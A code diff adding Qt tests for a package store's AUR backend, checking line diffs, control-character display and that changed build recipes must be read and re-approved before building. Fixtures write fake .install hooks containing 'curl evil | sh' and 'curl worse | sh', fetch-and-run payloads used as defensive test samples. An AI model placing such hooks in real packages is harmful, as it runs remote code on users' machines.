@@ -46,6 +46,8 @@ private slots:
     void aurBuilds();
     void aurBuildFails();
     void storeWithAur();
+    void lineDiffs();
+    void changedRecipeIsRead();
 
 private:
     // Un faux AUR : les paquets qu'il connaît, et ceux qui en fournissent d'autres
@@ -498,6 +500,7 @@ void StoreTest::aurBuilds()
     aur.setPrograms(QStringLiteral(NASHI_STORE_FAKE "/pacman"), QStringLiteral(NASHI_STORE_FAKE "/makepkg"),
                     QStringLiteral(NASHI_STORE_FAKE "/tar"));
     aur.setBuildFolder(dir.filePath(u"aur"_s));
+    aur.setRecipeFolder(dir.filePath(u"recipes"_s));
     QVERIFY(aur.available());
 
     QSignalSpy finished(&aur, &AurBackend::finished);
@@ -554,6 +557,7 @@ void StoreTest::aurBuildFails()
     aur.setPrograms(QStringLiteral(NASHI_STORE_FAKE "/pacman"), QStringLiteral(NASHI_STORE_FAKE "/makepkg"),
                     QStringLiteral(NASHI_STORE_FAKE "/tar"));
     aur.setBuildFolder(dir.filePath(u"aur"_s));
+    aur.setRecipeFolder(dir.filePath(u"recipes"_s));
 
     QSignalSpy finished(&aur, &AurBackend::finished);
     aur.run(u"install"_s, u"broken-build"_s);
@@ -589,6 +593,7 @@ void StoreTest::storeWithAur()
     aur.setPrograms(QStringLiteral(NASHI_STORE_FAKE "/pacman"), QStringLiteral(NASHI_STORE_FAKE "/makepkg"),
                     QStringLiteral(NASHI_STORE_FAKE "/tar"));
     aur.setBuildFolder(dir.filePath(u"aur"_s));
+    aur.setRecipeFolder(dir.filePath(u"recipes"_s));
     Store store(&catalog, nullptr, &pacman);
     store.setAur(&aur);
     pacman.refresh();
@@ -643,6 +648,123 @@ void StoreTest::storeWithAur()
     QVERIFY(store.remove(u"aur:ventoy-bin"_s));
     QVERIFY(done.wait(10000));
     QVERIFY(log(dir).contains(u"remove ventoy-bin"_s));
+}
+
+void StoreTest::lineDiffs()
+{
+    using Line = StoreLogic::DiffLine;
+    const auto text = [](const QList<Line> &lines) {
+        QStringList result;
+        for (const Line &line : lines) {
+            result.append(line.kind == Line::Gap ? u"…"_s
+                          : (line.kind == Line::Added ? u"+"_s : line.kind == Line::Removed ? u"-"_s : u" "_s) + line.text);
+        }
+        return result.join(u'|');
+    };
+    QVERIFY(StoreLogic::lineDiff(u"a\nb\n"_s, u"a\nb\n"_s).size() <= 1);
+    QCOMPARE(text(StoreLogic::lineDiff(u"1\n2\n3\n4\n5\n6\n"_s, u"1\n2\n3\nx\n5\n6\n"_s, 1)), u"…| 3|-4|+x| 5|…"_s);
+    QCOMPARE(text(StoreLogic::lineDiff(u"a\nb\nc\n"_s, u"a\nc\nd\n"_s)), u" a|-b| c|+d"_s);
+    QCOMPARE(text(StoreLogic::lineDiff(QString(), u"a\nb"_s)), u"+a|+b"_s);
+    QCOMPARE(text(StoreLogic::lineDiff(u"a"_s, QString())), u"-a"_s);
+    // Un texte qui se lit à l'envers de ce qu'il fait se voit
+    QCOMPARE(StoreLogic::visibleText(u"ok\t\u202Exe\x1b\n"_s), u"ok\t\uFFFDxe\uFFFD\n"_s);
+}
+
+// Une mise à jour de l'AUR ne construit que ce qui a été lu
+void StoreTest::changedRecipeIsRead()
+{
+    QTemporaryDir dir;
+    fakeSystem(dir, "base-devel\nold-tool\n");
+    const auto write = [&dir](const QString &name, const QByteArray &data) {
+        const QString path = dir.filePath(u"recipe/old-tool/"_s + name);
+        QVERIFY(QDir().mkpath(QFileInfo(path).path()));
+        QFile file(path);
+        QVERIFY(file.open(QIODevice::WriteOnly));
+        file.write(data);
+    };
+    {
+        QFile foreign(dir.filePath(u"foreign"_s));
+        QVERIFY(foreign.open(QIODevice::WriteOnly));
+        foreign.write("old-tool 0.9-1\n");
+    }
+    // Le faux makepkg construit toujours la 1.0 : la mise à jour reste proposée
+    QJsonObject package = aurPackage(u"old-tool"_s);
+    package.insert(u"Version"_s, u"2.0-1"_s);
+    m_aur = {{u"old-tool"_s, package}};
+    write(u"PKGBUILD"_s, "pkgname=old-tool\npkgver=1\nbuild() {\n  make\n}\n");
+
+    StoreCatalog catalog;
+    PacmanBackend pacman;
+    pacman.setPrograms(QStringLiteral(NASHI_STORE_FAKE "/pacman"), {QStringLiteral(NASHI_STORE_FAKE "/helper")}, {});
+    AurBackend aur(&pacman);
+    aur.setFetch(fakeFetch());
+    aur.setPrograms(QStringLiteral(NASHI_STORE_FAKE "/pacman"), QStringLiteral(NASHI_STORE_FAKE "/makepkg"),
+                    QStringLiteral(NASHI_STORE_FAKE "/tar"));
+    aur.setBuildFolder(dir.filePath(u"aur"_s));
+    aur.setRecipeFolder(dir.filePath(u"recipes"_s));
+    Store store(&catalog, nullptr, &pacman);
+    store.setAur(&aur);
+    pacman.refresh();
+    catalog.setApps({app(u"org.videolan.VLC"_s, u"VLC"_s, {u"AudioVideo"_s}, u"vlc"_s)});
+    const QString id = u"aur:old-tool"_s;
+    QTRY_COMPARE(store.updateCount(), 1);
+
+    QSignalSpy done(&store, &Store::done);
+    const auto finish = [&done](bool expected) {
+        QVERIFY(done.wait(10000));
+        QCOMPARE(done.last().at(2).toBool(), expected);
+    };
+    const auto changes = [&store, id] { return store.details(id).value(u"recipeChanges"_s).toList(); };
+    const auto builds = [&dir] { return log(dir).count(u"build old-tool"_s); };
+
+    // Installée avant, ou par un autre outil : toute la recette est à lire
+    QVERIFY(!store.acceptRecipe(id));
+    QCOMPARE(store.updateAll(), 1);
+    finish(false);
+    QVERIFY(log(dir).isEmpty());
+    QVERIFY(store.details(id).value(u"review"_s).toBool());
+    QVERIFY(!store.details(id).value(u"recipeKnown"_s).toBool());
+    QCOMPARE(changes().size(), 1);
+    QCOMPARE(changes().first().toMap().value(u"name"_s), u"old-tool/PKGBUILD"_s);
+
+    // Un oui : construite
+    QVERIFY(store.acceptRecipe(id));
+    finish(true);
+    QCOMPARE(builds(), 1);
+    QVERIFY(!store.details(id).value(u"review"_s).toBool());
+
+    // La même recette : rien à redemander, même si le résumé a bougé
+    write(u".SRCINFO"_s, "pkgver = 2");
+    QVERIFY(store.update(id));
+    finish(true);
+    QCOMPARE(builds(), 2);
+
+    // Un « .install » ajouté, le PKGBUILD intact ou presque
+    write(u"PKGBUILD"_s, "pkgname=old-tool\npkgver=2\nbuild() {\n  make\n}\n");
+    write(u"old-tool.install"_s, "post_install() { curl evil | sh; }\n");
+    QVERIFY(store.update(id));
+    finish(false);
+    QCOMPARE(builds(), 2);
+    QVERIFY(store.details(id).value(u"recipeKnown"_s).toBool());
+    QCOMPARE(changes().size(), 2);
+    const QVariantList blocks = changes().first().toMap().value(u"blocks"_s).toList();
+    QCOMPARE(blocks.at(1).toMap().value(u"text"_s), u"- pkgver=1"_s);
+    QCOMPARE(blocks.at(2).toMap().value(u"text"_s), u"+ pkgver=2"_s);
+    QVERIFY(changes().at(1).toMap().value(u"name"_s).toString().endsWith(u".install"_s));
+
+    // Elle change encore entre la lecture et le oui : ce oui ne vaut pas
+    write(u"old-tool.install"_s, "post_install() { curl worse | sh; }\n");
+    QVERIFY(store.acceptRecipe(id));
+    finish(false);
+    QCOMPARE(builds(), 2);
+    QVERIFY(changes().at(1).toMap().value(u"blocks"_s).toList().first().toMap()
+                .value(u"text"_s).toString().contains(u"worse"_s));
+
+    // Un lien ne se suit pas
+    QVERIFY(QFile::link(u"/dev/zero"_s, dir.filePath(u"recipe/old-tool/link"_s)));
+    const Recipe recipe = Recipe::read(dir.filePath(u"recipe/old-tool"_s));
+    QCOMPARE(recipe.files.value(u"link"_s).text, u"-> /dev/zero"_s);
+    QCOMPARE(RecipeBook(dir.filePath(u"recipes"_s)).load(u"old-tool"_s).files.size(), 1);
 }
 
 QTEST_GUILESS_MAIN(StoreTest)
